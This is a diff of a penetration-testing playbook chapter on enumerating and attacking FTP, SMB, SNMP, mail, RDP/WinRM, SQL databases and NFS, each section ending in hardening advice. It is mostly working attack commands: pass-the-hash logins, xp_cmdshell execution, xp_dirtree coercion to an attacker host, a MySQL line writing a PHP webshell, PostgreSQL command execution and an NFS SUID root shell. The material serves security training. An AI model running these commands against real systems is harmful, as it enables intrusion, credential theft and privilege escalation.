@@ -1,6 +1,6 @@
 ---
 title: "Service & Protocol Attacks (FTP, SMB, DNS, Email, RDP & Databases)"
-description: "Unified decision tree and practical enumeration playbook for core network services: FTP, SMB, NFS, SNMP, DNS, SMTP/IMAP/POP3, RDP, WinRM, and SQL databases."
+description: "First-principles protocol enumeration and attack playbook for FTP, SMB/NetBIOS, SNMP, SMTP/IMAP/POP3, RDP, WinRM, MSSQL, MySQL, PostgreSQL, and NFS—complete tool syntax, flag breakdowns, and defensive hardening."
 chapter: 2
 phase: "Service Attack Surface"
 difficulty: "foundational"
@@ -15,193 +15,230 @@ relatedLinks:
 
 ## Operational Triage Decision Tree
 
-Once Nmap finishes, avoid randomly running exploits. Triage open ports by **likelihood of credentials, misconfigurations, and code execution**:
+After port discovery finishes, triage open ports systematically by **likelihood of credential exposure, misconfiguration, and direct command execution**:
 
 ```text
 Open Port Found
- ├── 21 (FTP)          ──> Anonymous login? Uploadable web root? Readable configs?
- ├── 22 (SSH)          ──> Banner/version, user enum, key reuse, auth methods
+ ├── 21 (FTP)          ──> Anonymous login? Writable web root? Readable configs?
+ ├── 22 (SSH)          ──> Banner/version, key reuse, auth methods, port forwarding
  ├── 25/110/143 (Mail) ──> VRFY/EXPN, open relay, mailbox credential reuse
- ├── 53 (DNS)          ──> AXFR, internal SRV records, AD DC discovery
+ ├── 53 (DNS)          ──> AXFR, AD SRV records, internal zone leaks
  ├── 80/443/8080 (Web) ──> Tech stack, vhosts, APIs, auth bypass, upload, RCE
- ├── 139/445 (SMB)     ──> Null session, signing, readable shares, GPP Groups.xml
- ├── 161 (SNMP/UDP)    ──> Community strings (`public`/`private`), process list leak
- ├── 1433/3306/5432    ──> Default/blank creds, xp_cmdshell, FILE read/write, UDF
- ├── 2049 (NFS)        ──> `showmount -e`, `no_root_squash`, readable home dirs
- ├── 3389 (RDP)        ──> NLA status, BlueKeep/CVE checks, valid credential access
- └── 5985/5986 (WinRM) ──> Credentialed PowerShell shell via `evil-winrm`
+ ├── 139/445 (SMB)     ──> Null session, signing status, shares, GPP Groups.xml
+ ├── 161 (SNMP/UDP)    ──> Community strings (public/private), process cmdlines
+ ├── 1433/3306/5432    ──> Default creds, xp_cmdshell, FILE read/write, COPY PROGRAM
+ ├── 2049 (NFS)        ──> showmount -e, no_root_squash, readable SSH/home dirs
+ ├── 3389 (RDP)        ──> NLA status, encryption layer, PtH (Restricted Admin)
+ └── 5985/5986 (WinRM) ──> Interactive PowerShell shell via evil-winrm
 ```
 
 ---
 
 ## 1. FTP (TCP 21)
 
-FTP transmits credentials and data in cleartext unless wrapped in FTPS (`990`). Always test anonymous authentication first and check whether the FTP root overlaps with a web server directory.
+FTP separates its **control channel** (`21/tcp`) from its **data channel** (`20/tcp` active or ephemeral high ports in passive mode) and sends both credentials and payloads in **cleartext** unless wrapped in FTPS (`990/tcp`).
 
 ```bash
-# Nmap check for anonymous login and bounce
+# Check anonymous login, bounce attack, and system banner
 nmap -sV -p 21 --script ftp-anon,ftp-bounce,ftp-syst <TARGET_IP>
 
-# Connect and list hidden files recursively
-ftp <TARGET_IP> # user: anonymous / pass: anonymous
-ftp> ls -la
-ftp> binary
+# Interactive login & recursive download
+ftp <TARGET_IP>          # user: anonymous / pass: anonymous
+ftp> binary              # Prevents CRLF corruption of executables/archives
+ftp> prompt off          # Disables per-file confirmation during mget
+ftp> ls -la              # Shows hidden dotfiles (.htaccess, .env)
 ftp> mget *
+
+# Mirror entire readable FTP tree with wget
+wget -r --no-parent --ftp-user=anonymous --ftp-password=anonymous ftp://<TARGET_IP>/
 ```
 
-**High-value findings**: Web application source code, `web.config`, backup archives (`.zip`, `.bak`), SSH keys, or writable directories mapped to HTTP where uploading a webshell yields RCE.
+**High-value targets:** Web source code, `web.config`, `.zip`/`.bak` archives, SSH keys, or writable directories shared with HTTP (upload webshell → RCE).
 
-**Defense**: Replace plain FTP with SFTP or FTPS, disable anonymous write/read access, and isolate FTP directories from web roots.
+**Defense:** Replace plain FTP with SFTP (`22/tcp`) or FTPS, disable anonymous read/write access, and isolate FTP directories from web roots.
 
 ---
 
 ## 2. SMB & NetBIOS (TCP 139 / 445)
 
-SMB is the single richest enumeration target on Windows and Samba networks. It exposes shares, user lists, password policies, named pipes, and Group Policy files (`SYSVOL`/`NETLOGON`).
+SMB (`Server Message Block`) handles file/printer sharing, named pipes (`IPC$`, `svcctl`, `samr`, `lsarpc`), and Active Directory Group Policy delivery (`SYSVOL`, `NETLOGON`).
 
-### How SMB Fits Into Attacks
+### Why SMB Signing Matters
 
-- **Null / Guest sessions**: Often allow share listing and RID cycling without credentials.
-- **SMB Signing Disabled**: Enables **NTLM Relay** attacks (covered in Chapter 09). Always record signing status during initial triage.
-- **Domain Shares**: `SYSVOL` and `NETLOGON` frequently contain legacy login scripts, `.vbs`/`.bat` files with hardcoded credentials, or historical Group Policy Preferences (`Groups.xml` containing AES-256 `cpassword` encrypted with a **publicly documented Microsoft key**).
+SMB signing attaches a cryptographic HMAC/AES signature to every SMB packet so an attacker cannot modify or relay packets in transit. When **SMB signing is disabled** (common default on Windows workstations and some member servers), attackers can execute **NTLM Relay** attacks (`Responder` + `impacket-ntlmrelayx`).
+
+### Complete SMB Enumeration Workflow (`NetExec`, `smbclient`, `enum4linux-ng`)
 
 ```bash
-# Modern unified enumeration with NetExec (nxc)
-nxc smb <TARGET_IP>                                   # OS, domain, SMB signing status
-nxc smb <TARGET_IP> -u '' -p '' --shares              # Null session share check
-nxc smb <TARGET_IP> -u 'guest' -p '' --shares         # Guest session share check
-nxc smb <TARGET_IP> -u 'user' -p 'pass' --shares      # Authenticated share perms
-nxc smb <TARGET_IP> -u 'user' -p 'pass' --users       # Enumerate domain users
-nxc smb <TARGET_IP> -u 'user' -p 'pass' --pass-pol    # Password & lockout policy
-nxc smb <TARGET_IP> -u 'user' -p 'pass' --rid-brute   # RID cycling for usernames
+# 1. Unauthenticated triage (OS, domain, build, SMBv1, signing status)
+nxc smb <TARGET_IP>
 
-# Connect interactively with smbclient
+# 2. Null & Guest session share enumeration
+nxc smb <TARGET_IP> -u '' -p '' --shares
+nxc smb <TARGET_IP> -u 'guest' -p '' --shares
+
+# 3. Authenticated enumeration (shares, users, groups, password policy, RID cycling)
+nxc smb <TARGET_IP> -u '<USER>' -p '<PASS>' --shares
+nxc smb <TARGET_IP> -u '<USER>' -p '<PASS>' --users
+nxc smb <TARGET_IP> -u '<USER>' -p '<PASS>' --groups
+nxc smb <TARGET_IP> -u '<USER>' -p '<PASS>' --pass-pol
+nxc smb <TARGET_IP> -u '<USER>' -p '<PASS>' --rid-brute 10000
+
+# 4. Automated spidering for sensitive files (config, password, kdbx, xml)
+nxc smb <TARGET_IP> -u '<USER>' -p '<PASS>' -M spider_plus --options DOWNLOAD_FLAG=True
+
+# 5. All-in-one SMB/RPC/LDAP report (Samba/Windows)
+enum4linux-ng -A <TARGET_IP>
+
+# 6. Interactive share browsing & recursive download with smbclient
 smbclient -L //<TARGET_IP> -N
 smbclient //<TARGET_IP>/Replication -N -c 'recurse ON; prompt OFF; mget *'
+smbclient //<TARGET_IP>/SYSVOL -U '<DOMAIN>/<USER>%<PASS>' -c 'recurse ON; prompt OFF; mget *'
 
-# Decrypt legacy GPP cpassword if Groups.xml is recovered
+# 7. Decrypt legacy Group Policy Preferences cpassword (MS14-025)
 gpp-decrypt "<CPASSWORD_BASE64>"
 ```
 
-**Defense**: Disable SMBv1, **require SMB signing** across all domain hosts and servers, restrict anonymous/null access (`RestrictAnonymous`), and audit `SYSVOL` for legacy GPP XML credentials.
+**Why `gpp-decrypt` works:** Microsoft published the static 32-byte AES-256 key used to encrypt `cpassword` values inside `Groups.xml` on MSDN. Even though MS14-025 stopped new creation, legacy XML files left inside `SYSVOL` remain trivially decryptable.
+
+**Defense:** Disable SMBv1, **enforce SMB signing** across all servers and workstations, set `RestrictAnonymous = 1/2`, and audit `SYSVOL` for legacy GPP XML credentials.
 
 ---
 
 ## 3. SNMP (UDP 161)
 
-SNMP v1 and v2c authenticate with plaintext community strings (`public`, `private`, `manager`). Readable OID trees often leak running processes **including command-line arguments and passwords**, installed software, network interfaces, and user accounts.
+SNMPv1 and v2c transmit plaintext **community strings** (`public` read-only, `private` read-write) with no cryptographic authentication. Readable MIB trees frequently leak **running process command lines containing plaintext passwords**, user lists, network tables, and installed software.
 
 ```bash
-# Brute-force community strings
+# 1. Brute-force community strings rapidly across a target list
 onesixtyone -c /usr/share/seclists/Discovery/SNMP/common-snmp-community-strings.txt <TARGET_IP>
 
-# Dump full MIB tree and filter interesting OIDs
-snmpwalk -v2c -c public <TARGET_IP> 1.3.6.1.2.1.25.4.2.1.5  # Running process parameters
-snmpwalk -v2c -c public <TARGET_IP> 1.3.6.1.4.1.77.1.2.25   # Windows user accounts
-snmpwalk -v2c -c public <TARGET_IP> 1.3.6.1.2.1.6.13.1.3    # Listening TCP ports
+# 2. Walk targeted high-value OIDs
+snmpwalk -v2c -c public <TARGET_IP> 1.3.6.1.2.1.25.4.2.1.5   # hrSWRunParameters (process arguments)
+snmpwalk -v2c -c public <TARGET_IP> 1.3.6.1.4.1.77.1.2.25    # LanManager user accounts (Windows)
+snmpwalk -v2c -c public <TARGET_IP> 1.3.6.1.2.1.6.13.1.3     # Local listening TCP ports
+snmpwalk -v2c -c public <TARGET_IP> 1.3.6.1.2.1.1            # System info, OS, hostname, contact
+
+# 3. Full human-readable dump (slow but thorough)
+snmp-check <TARGET_IP> -c public
 ```
 
-**Defense**: Migrate to SNMPv3 with `authPriv` (SHA-256 + AES), restrict UDP 161 to management VLANs, and never pass secrets on process command lines.
+**Defense:** Migrate to SNMPv3 with `authPriv` (SHA-256 + AES), restrict UDP `161` to management VLANs only, and never pass secrets on process command lines.
 
 ---
 
 ## 4. Email Protocols (SMTP 25/465/587, POP3 110/995, IMAP 143/993)
 
-Email services reveal valid employee accounts (for targeted password spraying), internal relay paths, and—when credentials are obtained—password resets, VPN onboarding guides, and internal attachments.
+SMTP (`VRFY`, `EXPN`, `RCPT TO`) often exposes valid employee usernames for targeted password spraying, while misconfigured relays enable phishing impersonation.
 
 ```bash
-# Check SMTP commands, open relay, and user enumeration
+# Enumerate SMTP capabilities, open relay status, and users via Nmap
 nmap -p 25,465,587 --script smtp-commands,smtp-open-relay,smtp-enum-users <TARGET_IP>
 
-# Enumerate users via VRFY / RCPT TO
-smtp-user-enum -M VRFY -U users.txt -t <TARGET_IP>
+# Username enumeration with smtp-user-enum
+smtp-user-enum -M VRFY -U /usr/share/seclists/Usernames/top-usernames-shortlist.txt -t <TARGET_IP>
 smtp-user-enum -M RCPT -U users.txt -D corp.example -t <TARGET_IP>
 
-# Authenticate to IMAP with recovered credentials
-curl -k --url "imaps://<TARGET_IP>/INBOX" --user "user:pass" --request "EXAMINE INBOX"
+# Read IMAP mailbox with recovered credentials
+curl -k --url "imaps://<TARGET_IP>/INBOX" --user "<USER>:<PASS>" --request "EXAMINE INBOX"
+curl -k --url "imaps://<TARGET_IP>/INBOX;UID=1" --user "<USER>:<PASS>"
 ```
 
-**Defense**: Disable `VRFY`/`EXPN`, enforce authenticated submission with TLS, configure SPF/DKIM/DMARC, and alert on suspicious relay attempts.
+**Defense:** Disable `VRFY`/`EXPN`, enforce authenticated TLS submission (`587`/`465`), deploy SPF/DKIM/DMARC, and alert on unexpected internal relay attempts.
 
 ---
 
 ## 5. RDP (TCP 3389) & WinRM (TCP 5985 / 5986)
 
-RDP and WinRM are primary interactive access services on Windows.
+- **RDP:** Graphical remote desktop. Check whether **Network Level Authentication (NLA)** is enforced (requires pre-authentication before creating a full RDP session, sharply reducing unauthenticated attack surface).
+- **WinRM:** WS-Management over HTTP (`5985`) or HTTPS (`5986`). Standard administrative PowerShell remoting interface.
 
 ```bash
-# Check RDP security layer, NLA, and hostname
+# RDP encryption, NLA, hostname & AD domain leak via NTLM info
 nmap -p 3389 --script rdp-ntlm-info,rdp-enum-encryption <TARGET_IP>
 
-# Interactive RDP login (supports clipboard + drive forwarding)
+# Interactive RDP login (clipboard + dynamic resolution)
 xfreerdp3 /v:<TARGET_IP> /u:<USER> /p:'<PASS>' /d:<DOMAIN> +clipboard /dynamic-resolution
 
-# Pass-the-Hash via RDP (requires Restricted Admin mode enabled)
+# Pass-the-Hash over RDP (requires Restricted Admin mode enabled on target)
 xfreerdp3 /v:<TARGET_IP> /u:<USER> /pth:<NT_HASH> /d:<DOMAIN>
 
 # Interactive WinRM shell (password or NTLM hash)
 evil-winrm -i <TARGET_IP> -u '<USER>' -p '<PASS>'
 evil-winrm -i <TARGET_IP> -u '<USER>' -H '<NT_HASH>'
+# HTTPS WinRM with Kerberos ticket:
+export KRB5CCNAME=user.ccache
+evil-winrm -i dc01.corp.local -r corp.local -S
 ```
 
-**Historical & Modern RDP CVEs**: Verify patch levels against **BlueKeep** (`CVE-2019-0708`), **DejaBlue** (`CVE-2019-1181/1182`), and RDG/Gateway issues before considering exploitation—never fire memory-corruption exploits blindly on production hosts.
-
-**Defense**: Require NLA (`Network Level Authentication`), place RDP behind a VPN/bastion with MFA, enforce `Remote Desktop Users` least privilege, and monitor Event ID `4624` (Logon Type `10` for RDP, Type `3` for WinRM).
+**Defense:** Require NLA on RDP, place RDP/WinRM behind jump hosts or VPN + MFA, enforce `Remote Desktop Users` and `Remote Management Users` least privilege, and monitor Event ID `4624` (`Logon Type 10` = RDP, `Logon Type 3` = WinRM).
 
 ---
 
 ## 6. SQL Databases (MSSQL 1433, MySQL 3306, PostgreSQL 5432)
 
-Databases often bridge a low-privilege credential into operating system command execution or cross-domain NTLM hash capture.
+Databases bridge application/credential access directly into **OS command execution**, **file read/write**, or **outbound NTLM hash coercion**.
 
 ### MSSQL (TCP 1433)
 
 ```bash
-# Authenticate and enumerate linked servers / privileges
+# Authenticate using Windows (domain/local) or SQL auth
 impacket-mssqlclient <DOMAIN>/<USER>:'<PASS>'@<TARGET_IP> -windows-auth
+impacket-mssqlclient sa:'<PASS>'@<TARGET_IP>
 
-# Inside mssqlclient:
-SQL> enum_impersonate
-SQL> enum_links
-SQL> enable_xp_cmdshell
+# Inside mssqlclient shell:
+SQL> enum_impersonate          # Check EXECUTE AS LOGIN impersonation chains
+SQL> enum_links                # Discover linked SQL servers (lateral movement!)
+SQL> enable_xp_cmdshell        # Requires sysadmin
 SQL> xp_cmdshell whoami
 
-# Capture service account Net-NTLMv2 hash via Responder (coerced SMB auth)
+# Coerce outbound SMB auth -> capture service account Net-NTLMv2 in Responder
 SQL> xp_dirtree '\\<ATTACKER_IP>\share'
 ```
 
 ### MySQL (TCP 3306) & PostgreSQL (TCP 5432)
 
 ```bash
-# MySQL: check secure_file_priv and read files / write webshell
+# MySQL: check file read/write privileges
 mysql -h <TARGET_IP> -u root -p -e "SHOW VARIABLES LIKE 'secure_file_priv';"
 mysql -h <TARGET_IP> -u root -p -e "SELECT LOAD_FILE('/etc/passwd');"
+mysql -h <TARGET_IP> -u root -p -e "SELECT '<?php system(\$_GET[\"cmd\"]); ?>' INTO OUTFILE '/var/www/html/s.php';"
 
-# PostgreSQL: command execution as postgres user (superuser)
+# PostgreSQL: OS command execution (requires superuser or pg_execute_server_program)
 psql -h <TARGET_IP> -U postgres
 postgres=# CREATE TABLE cmd_exec(cmd_output text);
 postgres=# COPY cmd_exec FROM PROGRAM 'id';
 postgres=# SELECT * FROM cmd_exec;
 ```
 
-**Defense**: Run DB engines under unprivileged accounts, disable `xp_cmdshell`, set `secure_file_priv`, restrict network exposure to application subnets only, and audit outbound SMB/UNC connections from database servers.
+**Defense:** Run DB services under low-privileged accounts (gMSA for MSSQL), keep `xp_cmdshell` disabled, restrict `secure_file_priv`, bind DB ports only to internal app subnets, and block outbound SMB (`445/tcp`) from database servers.
 
 ---
 
 ## 7. NFS (TCP/UDP 2049)
 
+Network File System (`NFS`) exports directories to remote hosts. If an export enables **`no_root_squash`**, a remote `root` user can write a root-owned `SUID` binary onto the mounted share and execute it locally on the target as `root`.
+
 ```bash
-# List exported shares and allowed subnets
+# Enumerate exported shares and allowed client CIDRs
 showmount -e <TARGET_IP>
 
-# Mount locally (if no_root_squash is enabled, a root-owned SUID binary on mount gives root)
-sudo mkdir -p /mnt/nfs && sudo mount -t nfs -o nolock <TARGET_IP>:/export /mnt/nfs
+# Mount share locally
+sudo mkdir -p /mnt/nfs
+sudo mount -t nfs -o nolock <TARGET_IP>:/export /mnt/nfs
+
+# If no_root_squash is active (from attacker root):
+cp /bin/bash /mnt/nfs/rootshell && sudo chmod +s /mnt/nfs/rootshell
+# On target (unprivileged): /export/rootshell -p
 ```
 
-**Defense**: Never use `no_root_squash` in `/etc/exports`; enforce `root_squash` and restrict exports to explicit IP allow-lists.
+**Defense:** Enforce `root_squash` on all exports, restrict client access to explicit IPs (not `*`), and prefer NFSv4 with Kerberos (`sec=krb5p`).
 
 ---
 
-## Next Step
+## References
 
-After discovering an exploitable surface and obtaining initial execution, move to **Chapter 03: Web Application Exploitation** (for HTTP/API surfaces) or **Chapter 04: Shells, Post-Exploitation Triage & Universal File Transfers**.
+- Microsoft Learn — [Overview of SMB Signing (`[MS-SMB2]`)](https://learn.microsoft.com/en-us/windows-server/storage/file-server/smb-signing)
+- Microsoft Security Bulletin — [MS14-025: Vulnerability in Group Policy Preferences](https://learn.microsoft.com/en-us/security-updates/securitybulletins/2014/ms14-025)
+- NetExec Documentation — [Official `nxc` Wiki](https://www.netexec.wiki/)
+- MITRE ATT&CK — [T1135: Network Share Discovery](https://attack.mitre.org/techniques/T1135/) & [T1021: Remote Services](https://attack.mitre.org/techniques/T1021/)
